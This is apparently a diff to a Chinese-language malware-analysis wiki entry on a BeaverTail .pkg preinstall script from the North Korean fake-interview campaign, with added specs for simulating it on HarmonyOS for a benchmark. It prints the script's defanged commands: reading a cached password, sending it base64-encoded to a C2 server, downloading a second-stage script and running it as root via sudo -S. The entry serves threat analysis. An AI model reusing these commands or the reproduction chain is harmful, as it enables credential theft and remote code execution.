@@ -19,11 +19,13 @@ updated: 2026-12-06
 track: APT攻击
 source_pool: live_malwarebazaar
 parent_page: "wiki/[APT攻击] APT Campaigns/[APT] FlexibleFerret与BeaverTail朝鲜假面试报错诱装macOS视频与更新窃密.md"
-deception_subtype: silent_infostealer_dropper
+deception_subtype: apt_spearphish_chain
 analysis_depth: deep_byte_verified
 audit_verified_by: "claude-code/volcengine-deepseek-v4.1-flash"
 audit_verdict: RECLASSIFY_SUBTRACK
 audit_date: 2026-12-07
+behavior_5class: "其他社工投递"
+harmony_demo_mapping: "其他社工投递（APT 安装器投递链）：模拟假面试/视频更新 .pkg 触发安装脚本静默执行，读取本地缓存的凭据文件并 base64 外传，再下载二阶段脚本以高权限后台执行；鸿蒙 PC 侧用安装向导 + ohos.permission.ACCESS_USER_FULL_DISK 等效文件访问 + 后台命令执行复现，sudo -S 提权环节以特权安装上下文模拟（鸿蒙无 sudo）"
 ---
 # [sample] BeaverTail_PreinstallSudo_247fdba5（朝鲜Contagious Interview .pkg preinstall脚本窃取缓存口令并sudo提权）
 
@@ -84,3 +86,29 @@ audit_date: 2026-12-07
 - MD 将该样本归入假密码弹窗的缓存口令复用链；但脚本本身没有任何 UI 密码框或登录框，属于无界面后台窃密投递器，应按静默窃密子轨重分类。
 - E8-MISSING-SOURCE-POOL 标记成立：节选 frontmatter 中无 source_pool 字段。
 <!-- CLAUDE_AUDIT_END -->
+
+---
+
+<!-- HARMONYOS_REPRO_START -->
+## 鸿蒙 PC 复现与行为链还原（Benchmark 构造规格）
+
+- **macOS 五类行为归属**：`其他社工投递`
+- **方案 A 归属赛道**：`APT攻击`（细分类型：`apt_spearphish_chain`）
+- **对应鸿蒙 PC 模拟目标**：其他社工投递（APT 安装器投递链）：模拟假面试/视频更新 .pkg 触发安装脚本静默执行，读取本地缓存的凭据文件并 base64 外传，再下载二阶段脚本以高权限后台执行；鸿蒙 PC 侧用安装向导 + ohos.permission.ACCESS_USER_FULL_DISK 等效文件访问 + 后台命令执行复现，sudo -S 提权环节以特权安装上下文模拟（鸿蒙无 sudo）
+- **界面诱骗规格（UI 复现要素）**：[实测字节] 本样本为 404 字节明文 bash，无自绘窗口、标题、图标、按钮或弹窗文案；[MD 记载/同族参考] 其作为朝鲜 Contagious Interview 假面试 .pkg 的 preinstall 脚本，由 macOS 系统 Installer 在管理员授权后静默执行；鸿蒙复现时用系统安装向导 + 假面试/视频更新包名承载，脚本侧只做静默凭据读取与外传，不设自绘弹窗
+
+### 端到端可复现行为链（供鸿蒙 PC 模拟实现）
+- Step 1 (投递与入口): [同族参考] 朝鲜 Contagious Interview 以假面试/视频更新 .pkg 诱导下载安装；[实测字节] 本样本为 .pkg 内执行的 bash（404 字节），由系统安装流程在授权后自动运行
+- Step 2 (身份伪装/绕过): [实测字节] 脚本 source ~/[.]myvars 读取此前缓存的凭据变量 $MY_PASWOR，借用系统安装器进程静默执行，无二次确认
+- Step 3 (诱骗界面与交互): [同族参考] 前置链以假面试报错/假密码框骗取用户密码并写入 ~/.myvars；本脚本字节内无任何 UI
+- Step 4 (关键系统API/命令调用): [实测字节] bpaswor=$(echo -n $MY_PASWOR | base64)；curl -X POST -H "Content-Type: text/plain" --data $bpaswor hxxp://172[.]86[.]93[.]139:3000/pawr/；curl -sk -A 206 -o /var/tmp/downx64[.]sh hxxps://raw[.]githubusercontent[.]com/RominaMabelRamirez/dify/refs/heads/bai/api/downx64[.]sh；echo $MY_PASWOR | sudo -S chmod +x /var/tmp/downx64[.]sh；echo $MY_PASWOR | sudo -S sh /var/tmp/downx64[.]sh &
+- Step 5 (窃密/持久化/外传): [实测字节] 缓存口令 base64 外传至 172[.]86[.]93[.]139:3000，二阶段 downx64.sh 以 root 权限后台执行；后续持久化与窃密载荷不在本 404 字节内
+
+### 深度静态逆向实证锚点（Mach-O 符号表 / ObjC / 签名 / DMG 内层 / 静态解密）
+- bash 明文：source ~/[.]myvars 读取缓存凭据变量 $MY_PASWOR（404 字节 text_preview 全文可见）
+- curl -X POST -H "Content-Type: text/plain" --data $bpaswor hxxp://172[.]86[.]93[.]139:3000/pawr/（base64 缓存口令外传）
+- curl -sk -A 206 -o /var/tmp/downx64[.]sh hxxps://raw[.]githubusercontent[.]com/RominaMabelRamirez/dify/refs/heads/bai/api/downx64[.]sh（GitHub raw 二阶段下载）
+- echo $MY_PASWOR | sudo -S chmod +x /var/tmp/downx64[.]sh 与 echo $MY_PASWOR | sudo -S sh /var/tmp/downx64[.]sh &（sudo -S 免交互提权执行）
+
+> **静态 vs 动态边界诚实声明**：404 字节 bash 全明文，缓存口令读取、base64 外传、GitHub raw 下载与 sudo -S 提权执行均为字节级实证；本脚本无弹窗/权限提示明文，pt_dossier（family_reference_only）的 PWD_DIALOG/TCC_PERM/A11Y_DOMINO 与行为1A/2/4 属 BeaverTail 家族参考，未冒充本脚本直出；外层 .pkg 诱饵与前置密码骗取环节依赖同族/MD 记载。
+<!-- HARMONYOS_REPRO_END -->
